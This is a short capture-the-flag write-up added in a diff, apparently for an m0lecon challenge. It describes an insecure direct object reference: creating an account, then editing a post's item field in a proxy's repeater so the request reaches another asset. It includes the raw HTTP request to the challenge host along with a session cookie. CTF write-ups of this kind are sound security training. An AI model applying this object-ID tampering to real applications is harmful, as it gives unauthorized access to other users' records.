@@ -1,0 +1,16 @@
+Create an account and view all the post
+Access to a post
+Using repeater modify the field of the item 
+of the post with accessing to the asset number 1
+The flag will be at the end
+
+GET /results/1 HTTP/1.1
+Host: 4ac3d0fb-7715-4aa3-aacc-42c6260dc08a.offsec.m0lecon.it:8001
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://4ac3d0fb-7715-4aa3-aacc-42c6260dc08a.offsec.m0lecon.it:8001/dashboard
+Accept-Encoding: gzip, deflate, br
+Cookie: session=eyJ1c2VyX2lkIjogMiwgInVzZXJuYW1lIjogIjEyMzQifQ==.acFIkg.elewq5hI5qsSbUuF-R8rbhNvJyU
+Connection: keep-alive
